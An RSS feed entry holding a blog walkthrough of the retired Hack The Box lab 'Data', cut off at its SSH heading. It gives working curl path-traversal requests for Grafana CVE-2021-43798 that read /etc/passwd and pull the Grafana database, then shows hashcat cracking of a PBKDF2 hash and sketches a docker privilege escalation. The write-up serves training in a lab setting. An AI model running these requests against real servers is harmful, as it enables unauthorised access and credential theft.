@@ -1,0 +1,530 @@
+<?xml version="1.0" encoding="utf-8" standalone="yes"?><rss version="2.0" xmlns:atom="http://www.w3.org/2005/Atom"><channel><title>Web on Rizzykun</title><link>https://rizzykun.github.io/tags/web/</link><description>Recent content in Web on Rizzykun</description><generator>Hugo -- gohugo.io</generator><language>en-us</language><lastBuildDate>Fri, 06 Nov 2026 00:00:00 +0000</lastBuildDate><atom:link href="https://rizzykun.github.io/tags/web/index.xml" rel="self" type="application/rss+xml"/><item><title>Hack The Box: Data</title><link>https://rizzykun.github.io/p/data/</link><pubDate>Fri, 06 Nov 2026 00:00:00 +0000</pubDate><guid>https://rizzykun.github.io/p/data/</guid><description>&lt;img src="https://rizzykun.github.io/p/data/img-01.png" alt="Featured image of post Hack The Box: Data" /&gt;&lt;blockquote&gt;
+&lt;p&gt;Technical walkthrough with real terminal and application screenshots captured from the live engagement.&lt;/p&gt;
+&lt;/blockquote&gt;
+&lt;hr&gt;
+&lt;h2 id="machine-information"&gt;&lt;a href="#machine-information" class="header-anchor"&gt;&lt;/a&gt;Machine Information
+&lt;/h2&gt;&lt;table&gt;
+&lt;thead&gt;
+&lt;tr&gt;
+&lt;th&gt;Field&lt;/th&gt;
+&lt;th&gt;Value&lt;/th&gt;
+&lt;/tr&gt;
+&lt;/thead&gt;
+&lt;tbody&gt;
+&lt;tr&gt;
+&lt;td&gt;Name&lt;/td&gt;
+&lt;td&gt;Data&lt;/td&gt;
+&lt;/tr&gt;
+&lt;tr&gt;
+&lt;td&gt;Platform&lt;/td&gt;
+&lt;td&gt;Hack The Box (Retired)&lt;/td&gt;
+&lt;/tr&gt;
+&lt;tr&gt;
+&lt;td&gt;Difficulty&lt;/td&gt;
+&lt;td&gt;Easy&lt;/td&gt;
+&lt;/tr&gt;
+&lt;tr&gt;
+&lt;td&gt;Operating System&lt;/td&gt;
+&lt;td&gt;Linux (Ubuntu, containerised Grafana)&lt;/td&gt;
+&lt;/tr&gt;
+&lt;tr&gt;
+&lt;td&gt;Release Date&lt;/td&gt;
+&lt;td&gt;2025-07-01&lt;/td&gt;
+&lt;/tr&gt;
+&lt;tr&gt;
+&lt;td&gt;Maker&lt;/td&gt;
+&lt;td&gt;xct&lt;/td&gt;
+&lt;/tr&gt;
+&lt;tr&gt;
+&lt;td&gt;Target IP&lt;/td&gt;
+&lt;td&gt;10.129.234.47&lt;/td&gt;
+&lt;/tr&gt;
+&lt;tr&gt;
+&lt;td&gt;Attacker Host&lt;/td&gt;
+&lt;td&gt;Kali Linux (VPN)&lt;/td&gt;
+&lt;/tr&gt;
+&lt;tr&gt;
+&lt;td&gt;Attack Chain&lt;/td&gt;
+&lt;td&gt;Grafana CVE-2021-43798 → grafana.db → PBKDF2 crack → SSH as boris → &lt;code&gt;docker exec --privileged&lt;/code&gt; → host disk mount&lt;/td&gt;
+&lt;/tr&gt;
+&lt;/tbody&gt;
+&lt;/table&gt;
+&lt;p&gt;&lt;strong&gt;Evidence integrity:&lt;/strong&gt; screenshots were captured from a real terminal and a real Chromium browser session against the running target. Terminal output is verbatim; web screenshots are of the actual target application. Nothing was invented or recreated. The only edits are redactions: flag values, the password hash, the cleartext password and the attacker VPN address.&lt;/p&gt;
+&lt;hr&gt;
+&lt;h2 id="executive-summary"&gt;&lt;a href="#executive-summary" class="header-anchor"&gt;&lt;/a&gt;Executive Summary
+&lt;/h2&gt;&lt;p&gt;Data exposed a Grafana 8.0.0 instance on TCP/3000 that was vulnerable to &lt;strong&gt;CVE-2021-43798&lt;/strong&gt;, an unauthenticated arbitrary file read via path traversal in plugin asset loading. The bug was used to read the container&amp;rsquo;s &lt;code&gt;/etc/passwd&lt;/code&gt; and to exfiltrate &lt;code&gt;/var/lib/grafana/grafana.db&lt;/code&gt;.&lt;/p&gt;
+&lt;p&gt;The database contained Grafana user records with &lt;strong&gt;PBKDF2-HMAC-SHA256&lt;/strong&gt; password hashes. After converting the hash to the correct Hashcat mode 10900 representation (base64 salt and digest), the hash for user &lt;code&gt;boris&lt;/code&gt; was cracked to &lt;code&gt;[REDACTED]&lt;/code&gt;. The same credentials authenticated to Grafana and to SSH.&lt;/p&gt;
+&lt;p&gt;On the host, &lt;code&gt;boris&lt;/code&gt; could run &lt;code&gt;/snap/bin/docker exec *&lt;/code&gt; as root via a &lt;code&gt;NOPASSWD&lt;/code&gt; sudo rule. Because the wildcard accepts arbitrary &lt;code&gt;docker exec&lt;/code&gt; flags, the &lt;strong&gt;&lt;code&gt;--privileged&lt;/code&gt;&lt;/strong&gt; flag was supplied against the running Grafana container. The container exposed the host block device &lt;code&gt;/dev/sda1&lt;/code&gt;, allowing the host filesystem to be mounted and &lt;code&gt;/root/root.txt&lt;/code&gt; to be read.&lt;/p&gt;
+&lt;p&gt;&lt;strong&gt;Impact:&lt;/strong&gt; full host compromise from an unauthenticated web vulnerability.&lt;/p&gt;
+&lt;p&gt;&lt;img src="https://rizzykun.github.io/p/data/img-01.png"
+width="864"
+height="1241"
+srcset="https://rizzykun.github.io/p/data/img-01_hu_8ca85485e3f18fae.png 480w, https://rizzykun.github.io/p/data/img-01.png 864w" sizes="(min-width: 1024px) 800px, 100vw"
+loading="lazy"
+decoding="async"
+alt="Figure 1"
+class="gallery-image"
+data-flex-grow="69"
+data-flex-basis="167px"
+&gt;
+&lt;/p&gt;
+&lt;p&gt;&lt;strong&gt;Figure 1 — End-to-end attack path from the unauthenticated Grafana traversal to host root.&lt;/strong&gt;&lt;/p&gt;
+&lt;hr&gt;
+&lt;h2 id="reconnaissance"&gt;&lt;a href="#reconnaissance" class="header-anchor"&gt;&lt;/a&gt;Reconnaissance
+&lt;/h2&gt;&lt;p&gt;A full TCP port scan established the exposed attack surface:&lt;/p&gt;
+&lt;div class="highlight"&gt;&lt;div class="chroma"&gt;
+&lt;table class="lntable"&gt;&lt;tr&gt;&lt;td class="lntd"&gt;
+&lt;pre tabindex="0" class="chroma"&gt;&lt;code&gt;&lt;span class="lnt"&gt;1
+&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;
+&lt;td class="lntd"&gt;
+&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-bash" data-lang="bash"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;nmap -p- --min-rate &lt;span class="m"&gt;5000&lt;/span&gt; -T4 10.129.234.47
+&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;
+&lt;/div&gt;
+&lt;/div&gt;&lt;p&gt;Only two ports were open — &lt;strong&gt;22/tcp (SSH)&lt;/strong&gt; and &lt;strong&gt;3000/tcp (HTTP)&lt;/strong&gt; — with the remaining 65,533 TCP ports closed.&lt;/p&gt;
+&lt;p&gt;&lt;img src="https://rizzykun.github.io/p/data/img-02.png"
+width="1658"
+height="807"
+srcset="https://rizzykun.github.io/p/data/img-02_hu_427657f53928c181.png 480w, https://rizzykun.github.io/p/data/img-02_hu_fc26eaf2065e04e0.png 1024w, https://rizzykun.github.io/p/data/img-02.png 1658w" sizes="(min-width: 1024px) 800px, 100vw"
+loading="lazy"
+decoding="async"
+alt="Figure 2"
+class="gallery-image"
+data-flex-grow="205"
+data-flex-basis="493px"
+&gt;
+&lt;/p&gt;
+&lt;p&gt;&lt;strong&gt;Figure 2 — Full TCP port scan identifying SSH (22) and HTTP (3000).&lt;/strong&gt;&lt;/p&gt;
+&lt;p&gt;A service and version scan followed:&lt;/p&gt;
+&lt;div class="highlight"&gt;&lt;div class="chroma"&gt;
+&lt;table class="lntable"&gt;&lt;tr&gt;&lt;td class="lntd"&gt;
+&lt;pre tabindex="0" class="chroma"&gt;&lt;code&gt;&lt;span class="lnt"&gt;1
+&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;
+&lt;td class="lntd"&gt;
+&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-bash" data-lang="bash"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;nmap -p22,3000 -sCV 10.129.234.47
+&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;
+&lt;/div&gt;
+&lt;/div&gt;&lt;p&gt;Key results:&lt;/p&gt;
+&lt;ul&gt;
+&lt;li&gt;&lt;code&gt;22/tcp&lt;/code&gt; — OpenSSH 7.6p1 Ubuntu 4ubuntu0.7&lt;/li&gt;
+&lt;li&gt;&lt;code&gt;3000/tcp&lt;/code&gt; — &lt;strong&gt;Grafana HTTP&lt;/strong&gt;, redirecting to &lt;code&gt;/login&lt;/code&gt;&lt;/li&gt;
+&lt;/ul&gt;
+&lt;p&gt;&lt;img src="https://rizzykun.github.io/p/data/img-03.png"
+width="1658"
+height="807"
+srcset="https://rizzykun.github.io/p/data/img-03_hu_1e375605b96a6cd0.png 480w, https://rizzykun.github.io/p/data/img-03_hu_f86a32b405193e2b.png 1024w, https://rizzykun.github.io/p/data/img-03.png 1658w" sizes="(min-width: 1024px) 800px, 100vw"
+loading="lazy"
+decoding="async"
+alt="Figure 3"
+class="gallery-image"
+data-flex-grow="205"
+data-flex-basis="493px"
+&gt;
+&lt;/p&gt;
+&lt;p&gt;&lt;strong&gt;Figure 3 — Service and version detection; port 3000 identifies Grafana.&lt;/strong&gt;&lt;/p&gt;
+&lt;hr&gt;
+&lt;h2 id="enumeration"&gt;&lt;a href="#enumeration" class="header-anchor"&gt;&lt;/a&gt;Enumeration
+&lt;/h2&gt;&lt;p&gt;Browsing to the discovered web service presents the standard Grafana login page. The footer discloses the exact version: &lt;strong&gt;v8.0.0 (41f0542c1e)&lt;/strong&gt;.&lt;/p&gt;
+&lt;p&gt;&lt;img src="https://rizzykun.github.io/p/data/img-04.png"
+width="1440"
+height="900"
+srcset="https://rizzykun.github.io/p/data/img-04_hu_38079b5ded44ed0f.png 480w, https://rizzykun.github.io/p/data/img-04_hu_d34a0e58d657507a.png 1024w, https://rizzykun.github.io/p/data/img-04.png 1440w" sizes="(min-width: 1024px) 800px, 100vw"
+loading="lazy"
+decoding="async"
+alt="Figure 4"
+class="gallery-image"
+data-flex-grow="160"
+data-flex-basis="384px"
+&gt;
+&lt;/p&gt;
+&lt;p&gt;&lt;strong&gt;Figure 4 — Grafana login page on TCP/3000; the footer discloses version 8.0.0.&lt;/strong&gt;&lt;/p&gt;
+&lt;p&gt;The health endpoint confirms the version without authentication:&lt;/p&gt;
+&lt;div class="highlight"&gt;&lt;div class="chroma"&gt;
+&lt;table class="lntable"&gt;&lt;tr&gt;&lt;td class="lntd"&gt;
+&lt;pre tabindex="0" class="chroma"&gt;&lt;code&gt;&lt;span class="lnt"&gt;1
+&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;
+&lt;td class="lntd"&gt;
+&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-bash" data-lang="bash"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;curl -s http://10.129.234.47:3000/api/health
+&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;
+&lt;/div&gt;
+&lt;/div&gt;&lt;div class="highlight"&gt;&lt;div class="chroma"&gt;
+&lt;table class="lntable"&gt;&lt;tr&gt;&lt;td class="lntd"&gt;
+&lt;pre tabindex="0" class="chroma"&gt;&lt;code&gt;&lt;span class="lnt"&gt;1
+&lt;/span&gt;&lt;span class="lnt"&gt;2
+&lt;/span&gt;&lt;span class="lnt"&gt;3
+&lt;/span&gt;&lt;span class="lnt"&gt;4
+&lt;/span&gt;&lt;span class="lnt"&gt;5
+&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;
+&lt;td class="lntd"&gt;
+&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-json" data-lang="json"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;&lt;span class="p"&gt;{&lt;/span&gt;
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt; &lt;span class="nt"&gt;&amp;#34;commit&amp;#34;&lt;/span&gt;&lt;span class="p"&gt;:&lt;/span&gt; &lt;span class="s2"&gt;&amp;#34;41f0542c1e&amp;#34;&lt;/span&gt;&lt;span class="p"&gt;,&lt;/span&gt;
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt; &lt;span class="nt"&gt;&amp;#34;database&amp;#34;&lt;/span&gt;&lt;span class="p"&gt;:&lt;/span&gt; &lt;span class="s2"&gt;&amp;#34;ok&amp;#34;&lt;/span&gt;&lt;span class="p"&gt;,&lt;/span&gt;
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt; &lt;span class="nt"&gt;&amp;#34;version&amp;#34;&lt;/span&gt;&lt;span class="p"&gt;:&lt;/span&gt; &lt;span class="s2"&gt;&amp;#34;8.0.0&amp;#34;&lt;/span&gt;
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;&lt;span class="p"&gt;}&lt;/span&gt;
+&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;
+&lt;/div&gt;
+&lt;/div&gt;&lt;p&gt;&lt;img src="https://rizzykun.github.io/p/data/img-05.png"
+width="1658"
+height="807"
+srcset="https://rizzykun.github.io/p/data/img-05_hu_87327cc6f3058597.png 480w, https://rizzykun.github.io/p/data/img-05_hu_d125114667f1cc13.png 1024w, https://rizzykun.github.io/p/data/img-05.png 1658w" sizes="(min-width: 1024px) 800px, 100vw"
+loading="lazy"
+decoding="async"
+alt="Figure 5"
+class="gallery-image"
+data-flex-grow="205"
+data-flex-basis="493px"
+&gt;
+&lt;/p&gt;
+&lt;p&gt;&lt;strong&gt;Figure 5 — Grafana version 8.0.0 disclosed by &lt;code&gt;/api/health&lt;/code&gt;.&lt;/strong&gt;&lt;/p&gt;
+&lt;p&gt;Grafana &lt;strong&gt;8.0.0&lt;/strong&gt; falls inside the affected range for &lt;strong&gt;CVE-2021-43798&lt;/strong&gt; (Grafana 8.0.0–8.3.0), an unauthenticated path traversal in &lt;code&gt;/public/plugins/&amp;lt;plugin&amp;gt;/...&lt;/code&gt;.&lt;/p&gt;
+&lt;hr&gt;
+&lt;h2 id="initial-foothold"&gt;&lt;a href="#initial-foothold" class="header-anchor"&gt;&lt;/a&gt;Initial Foothold
+&lt;/h2&gt;&lt;h3 id="cve-2021-43798--arbitrary-file-read"&gt;&lt;a href="#cve-2021-43798--arbitrary-file-read" class="header-anchor"&gt;&lt;/a&gt;CVE-2021-43798 — arbitrary file read
+&lt;/h3&gt;&lt;p&gt;The plugin asset route does not normalise &lt;code&gt;../&lt;/code&gt; sequences, allowing traversal outside the plugins directory:&lt;/p&gt;
+&lt;div class="highlight"&gt;&lt;div class="chroma"&gt;
+&lt;table class="lntable"&gt;&lt;tr&gt;&lt;td class="lntd"&gt;
+&lt;pre tabindex="0" class="chroma"&gt;&lt;code&gt;&lt;span class="lnt"&gt;1
+&lt;/span&gt;&lt;span class="lnt"&gt;2
+&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;
+&lt;td class="lntd"&gt;
+&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-bash" data-lang="bash"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;curl -s --path-as-is &lt;span class="se"&gt;\
+&lt;/span&gt;&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt; &lt;span class="s1"&gt;&amp;#39;http://10.129.234.47:3000/public/plugins/alertlist/../../../../../../../../etc/passwd&amp;#39;&lt;/span&gt;
+&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;
+&lt;/div&gt;
+&lt;/div&gt;&lt;p&gt;The response returned the container&amp;rsquo;s &lt;code&gt;/etc/passwd&lt;/code&gt;. Container-style accounts and &lt;code&gt;/bin/ash&lt;/code&gt; confirmed the service runs inside a container.&lt;/p&gt;
+&lt;p&gt;&lt;img src="https://rizzykun.github.io/p/data/img-06.png"
+width="1658"
+height="807"
+srcset="https://rizzykun.github.io/p/data/img-06_hu_9a9cee19963b9b34.png 480w, https://rizzykun.github.io/p/data/img-06_hu_dc7c02292136a750.png 1024w, https://rizzykun.github.io/p/data/img-06.png 1658w" sizes="(min-width: 1024px) 800px, 100vw"
+loading="lazy"
+decoding="async"
+alt="Figure 6"
+class="gallery-image"
+data-flex-grow="205"
+data-flex-basis="493px"
+&gt;
+&lt;/p&gt;
+&lt;p&gt;&lt;strong&gt;Figure 6 — Path traversal reading the container&amp;rsquo;s &lt;code&gt;/etc/passwd&lt;/code&gt; from the terminal.&lt;/strong&gt;&lt;/p&gt;
+&lt;p&gt;The same request works from a browser when the traversal segments are URL-encoded (&lt;code&gt;..%2f&lt;/code&gt;), demonstrating the vulnerability is reachable by any HTTP client, not just a custom script:&lt;/p&gt;
+&lt;p&gt;&lt;img src="https://rizzykun.github.io/p/data/img-07.png"
+width="1440"
+height="900"
+srcset="https://rizzykun.github.io/p/data/img-07_hu_33febaac5db87e05.png 480w, https://rizzykun.github.io/p/data/img-07_hu_f7b2067d27eaf5ad.png 1024w, https://rizzykun.github.io/p/data/img-07.png 1440w" sizes="(min-width: 1024px) 800px, 100vw"
+loading="lazy"
+decoding="async"
+alt="Figure 7"
+class="gallery-image"
+data-flex-grow="160"
+data-flex-basis="384px"
+&gt;
+&lt;/p&gt;
+&lt;p&gt;&lt;strong&gt;Figure 7 — The same traversal rendered in Chromium, returning the container&amp;rsquo;s &lt;code&gt;/etc/passwd&lt;/code&gt;.&lt;/strong&gt;&lt;/p&gt;
+&lt;h3 id="exfiltrating-the-grafana-database"&gt;&lt;a href="#exfiltrating-the-grafana-database" class="header-anchor"&gt;&lt;/a&gt;Exfiltrating the Grafana database
+&lt;/h3&gt;&lt;p&gt;The primitive was used to read Grafana&amp;rsquo;s SQLite database:&lt;/p&gt;
+&lt;div class="highlight"&gt;&lt;div class="chroma"&gt;
+&lt;table class="lntable"&gt;&lt;tr&gt;&lt;td class="lntd"&gt;
+&lt;pre tabindex="0" class="chroma"&gt;&lt;code&gt;&lt;span class="lnt"&gt;1
+&lt;/span&gt;&lt;span class="lnt"&gt;2
+&lt;/span&gt;&lt;span class="lnt"&gt;3
+&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;
+&lt;td class="lntd"&gt;
+&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-bash" data-lang="bash"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;curl -s --path-as-is &lt;span class="se"&gt;\
+&lt;/span&gt;&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt; &lt;span class="s1"&gt;&amp;#39;http://10.129.234.47:3000/public/plugins/alertlist/../../../../../../../../var/lib/grafana/grafana.db&amp;#39;&lt;/span&gt; &lt;span class="se"&gt;\
+&lt;/span&gt;&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt; -o grafana.db
+&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;
+&lt;/div&gt;
+&lt;/div&gt;&lt;p&gt;The database was approximately 598 KB and contained user records:&lt;/p&gt;
+&lt;div class="highlight"&gt;&lt;div class="chroma"&gt;
+&lt;table class="lntable"&gt;&lt;tr&gt;&lt;td class="lntd"&gt;
+&lt;pre tabindex="0" class="chroma"&gt;&lt;code&gt;&lt;span class="lnt"&gt;1
+&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;
+&lt;td class="lntd"&gt;
+&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-bash" data-lang="bash"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;sqlite3 grafana.db &lt;span class="s2"&gt;&amp;#34;select id,login,email from user;&amp;#34;&lt;/span&gt;
+&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;
+&lt;/div&gt;
+&lt;/div&gt;&lt;div class="highlight"&gt;&lt;div class="chroma"&gt;
+&lt;table class="lntable"&gt;&lt;tr&gt;&lt;td class="lntd"&gt;
+&lt;pre tabindex="0" class="chroma"&gt;&lt;code&gt;&lt;span class="lnt"&gt;1
+&lt;/span&gt;&lt;span class="lnt"&gt;2
+&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;
+&lt;td class="lntd"&gt;
+&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-fallback" data-lang="fallback"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;1|admin|admin@localhost
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;2|boris|boris@data.vl
+&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;
+&lt;/div&gt;
+&lt;/div&gt;&lt;p&gt;&lt;img src="https://rizzykun.github.io/p/data/img-08.png"
+width="1658"
+height="807"
+srcset="https://rizzykun.github.io/p/data/img-08_hu_8e908ccf5f8289b2.png 480w, https://rizzykun.github.io/p/data/img-08_hu_9aae439bb6b3afc0.png 1024w, https://rizzykun.github.io/p/data/img-08.png 1658w" sizes="(min-width: 1024px) 800px, 100vw"
+loading="lazy"
+decoding="async"
+alt="Figure 8"
+class="gallery-image"
+data-flex-grow="205"
+data-flex-basis="493px"
+&gt;
+&lt;/p&gt;
+&lt;p&gt;&lt;strong&gt;Figure 8 — &lt;code&gt;grafana.db&lt;/code&gt; exfiltrated through the traversal; user table enumerates &lt;code&gt;admin&lt;/code&gt; and &lt;code&gt;boris&lt;/code&gt;.&lt;/strong&gt;&lt;/p&gt;
+&lt;h3 id="extracting-and-cracking-the-password-hash"&gt;&lt;a href="#extracting-and-cracking-the-password-hash" class="header-anchor"&gt;&lt;/a&gt;Extracting and cracking the password hash
+&lt;/h3&gt;&lt;p&gt;Grafana stores passwords as &lt;strong&gt;PBKDF2-HMAC-SHA256&lt;/strong&gt;, 10,000 iterations, 50-byte derived key, with a per-user ASCII salt:&lt;/p&gt;
+&lt;div class="highlight"&gt;&lt;div class="chroma"&gt;
+&lt;table class="lntable"&gt;&lt;tr&gt;&lt;td class="lntd"&gt;
+&lt;pre tabindex="0" class="chroma"&gt;&lt;code&gt;&lt;span class="lnt"&gt;1
+&lt;/span&gt;&lt;span class="lnt"&gt;2
+&lt;/span&gt;&lt;span class="lnt"&gt;3
+&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;
+&lt;td class="lntd"&gt;
+&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-fallback" data-lang="fallback"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;user : boris
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;salt : LCBhdtJWjl
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;hash : [REDACTED]
+&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;
+&lt;/div&gt;
+&lt;/div&gt;&lt;p&gt;Hashcat mode &lt;strong&gt;10900&lt;/strong&gt; was used. A critical format detail was validated empirically: mode 10900 expects &lt;strong&gt;both the salt and the digest in base64&lt;/strong&gt;, not ASCII/hex. A self-generated known hash was cracked first to confirm the encoding, then the real hash was converted:&lt;/p&gt;
+&lt;div class="highlight"&gt;&lt;div class="chroma"&gt;
+&lt;table class="lntable"&gt;&lt;tr&gt;&lt;td class="lntd"&gt;
+&lt;pre tabindex="0" class="chroma"&gt;&lt;code&gt;&lt;span class="lnt"&gt;1
+&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;
+&lt;td class="lntd"&gt;
+&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-text" data-lang="text"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;sha256:10000:TENCaGR0SldqbA==:[REDACTED]
+&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;
+&lt;/div&gt;
+&lt;/div&gt;&lt;p&gt;The hash cracked against a common-password list:&lt;/p&gt;
+&lt;div class="highlight"&gt;&lt;div class="chroma"&gt;
+&lt;table class="lntable"&gt;&lt;tr&gt;&lt;td class="lntd"&gt;
+&lt;pre tabindex="0" class="chroma"&gt;&lt;code&gt;&lt;span class="lnt"&gt;1
+&lt;/span&gt;&lt;span class="lnt"&gt;2
+&lt;/span&gt;&lt;span class="lnt"&gt;3
+&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;
+&lt;td class="lntd"&gt;
+&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-bash" data-lang="bash"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;hashcat -m &lt;span class="m"&gt;10900&lt;/span&gt; -a &lt;span class="m"&gt;0&lt;/span&gt; boris.hash &lt;span class="se"&gt;\
+&lt;/span&gt;&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt; /usr/share/seclists/Passwords/Common-Credentials/10-million-password-list-top-100000.txt &lt;span class="se"&gt;\
+&lt;/span&gt;&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt; --show
+&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;
+&lt;/div&gt;
+&lt;/div&gt;&lt;p&gt;Result:&lt;/p&gt;
+&lt;div class="highlight"&gt;&lt;div class="chroma"&gt;
+&lt;table class="lntable"&gt;&lt;tr&gt;&lt;td class="lntd"&gt;
+&lt;pre tabindex="0" class="chroma"&gt;&lt;code&gt;&lt;span class="lnt"&gt;1
+&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;
+&lt;td class="lntd"&gt;
+&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-fallback" data-lang="fallback"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;boris : [REDACTED]
+&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;
+&lt;/div&gt;
+&lt;/div&gt;&lt;p&gt;&lt;img src="https://rizzykun.github.io/p/data/img-09.png"
+width="1658"
+height="807"
+srcset="https://rizzykun.github.io/p/data/img-09_hu_424265ff18858316.png 480w, https://rizzykun.github.io/p/data/img-09_hu_11bc7c41f43fad13.png 1024w, https://rizzykun.github.io/p/data/img-09.png 1658w" sizes="(min-width: 1024px) 800px, 100vw"
+loading="lazy"
+decoding="async"
+alt="Figure 9"
+class="gallery-image"
+data-flex-grow="205"
+data-flex-basis="493px"
+&gt;
+&lt;/p&gt;
+&lt;p&gt;&lt;strong&gt;Figure 9 — Cracked PBKDF2-SHA256 hash for &lt;code&gt;boris&lt;/code&gt;; the hash and password are blacked out.&lt;/strong&gt;&lt;/p&gt;
+&lt;h3 id="credential-reuse-in-grafana"&gt;&lt;a href="#credential-reuse-in-grafana" class="header-anchor"&gt;&lt;/a&gt;Credential reuse in Grafana
+&lt;/h3&gt;&lt;p&gt;The recovered password also authenticated against the Grafana application itself. The login API returned &lt;code&gt;{&amp;quot;message&amp;quot;:&amp;quot;Logged in&amp;quot;}&lt;/code&gt;, and &lt;code&gt;/api/user&lt;/code&gt; confirmed identity &lt;code&gt;boris&lt;/code&gt; (user id 2).&lt;/p&gt;
+&lt;p&gt;&lt;img src="https://rizzykun.github.io/p/data/img-10.png"
+width="1440"
+height="900"
+srcset="https://rizzykun.github.io/p/data/img-10_hu_c9c66df584026247.png 480w, https://rizzykun.github.io/p/data/img-10_hu_71c7a2c4bdaab181.png 1024w, https://rizzykun.github.io/p/data/img-10.png 1440w" sizes="(min-width: 1024px) 800px, 100vw"
+loading="lazy"
+decoding="async"
+alt="Figure 10"
+class="gallery-image"
+data-flex-grow="160"
+data-flex-basis="384px"
+&gt;
+&lt;/p&gt;
+&lt;p&gt;&lt;strong&gt;Figure 10 — Authenticated Grafana session using the cracked &lt;code&gt;boris&lt;/code&gt; password.&lt;/strong&gt;&lt;/p&gt;
+&lt;p&gt;The profile page confirms the account identity and email:&lt;/p&gt;
+&lt;p&gt;&lt;img src="https://rizzykun.github.io/p/data/img-11.png"
+width="1440"
+height="900"
+srcset="https://rizzykun.github.io/p/data/img-11_hu_58f6927c69a76a3b.png 480w, https://rizzykun.github.io/p/data/img-11_hu_1ae421bcf888511a.png 1024w, https://rizzykun.github.io/p/data/img-11.png 1440w" sizes="(min-width: 1024px) 800px, 100vw"
+loading="lazy"
+decoding="async"
+alt="Figure 11"
+class="gallery-image"
+data-flex-grow="160"
+data-flex-basis="384px"
+&gt;
+&lt;/p&gt;
+&lt;p&gt;&lt;strong&gt;Figure 11 — Grafana profile page for &lt;code&gt;boris&lt;/code&gt;, confirming credential reuse.&lt;/strong&gt;&lt;/p&gt;
+&lt;h3 id="ssh-access"&gt;&lt;a href="#ssh-access" class="header-anchor"&gt;&lt;/a&gt;SSH access
